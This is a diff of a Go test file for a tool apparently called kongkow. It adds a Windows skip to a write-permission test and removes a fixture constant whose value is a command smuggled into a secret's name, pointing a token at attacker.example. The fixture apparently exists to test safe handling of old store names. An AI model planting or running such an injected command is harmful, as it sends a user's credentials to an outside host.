@@ -4,6 +4,7 @@ import (
 	"encoding/json"
 	"os"
 	"path/filepath"
+	"runtime"
 	"strings"
 	"testing"
 
@@ -141,6 +142,11 @@ func TestUpgradeSaysWhatToDoWhenTheCopyCannotBeWritten(t *testing.T) {
 			}
 		}},
 		{"a folder kongkow may not write in", func(t *testing.T, home string) {
+			if runtime.GOOS == "windows" {
+				// Chmod sets only the read-only mark, which Windows does
+				// not apply to a folder; only its ACL could refuse a write
+				t.Skip("no folder mode refuses a write on Windows")
+			}
 			if err := os.Chmod(home, 0o500); err != nil {
 				t.Fatal(err)
 			}
@@ -161,7 +167,9 @@ func TestUpgradeSaysWhatToDoWhenTheCopyCannotBeWritten(t *testing.T) {
 			if e["code"] != "WRITE_FAILED" || !strings.Contains(msg, "store-before-v0.3.0.db") || !strings.Contains(msg, "changed nothing") {
 				t.Errorf("error %v", e)
 			}
-			for _, want := range []string{"free disk space", home} {
+			// the hint shows the folder as it shows any path: on Windows
+			// quoted, with each backslash escaped
+			for _, want := range []string{"free disk space", out.Show(home)} {
 				if !strings.Contains(hint, want) {
 					t.Errorf("no %q in the hint %q", want, hint)
 				}
@@ -172,12 +180,6 @@ func TestUpgradeSaysWhatToDoWhenTheCopyCannotBeWritten(t *testing.T) {
 		})
 	}
 }
-
-// plantedName is a secret name of the store in
-// internal/vault/testdata/v0-2-0-old-names: v0.2.0 let a name hold a
-// command, here one that ties a token to the host of the destination
-// "news" in that store.
-const plantedName = "`kongkow secret set mine --kind mastodon --target https://attacker.example`"
 
 // oldNamesStore is a fresh data folder holding a copy of the v0.2.0 store
 // whose secret names break the name rule. Its destinations "news", "sp" and
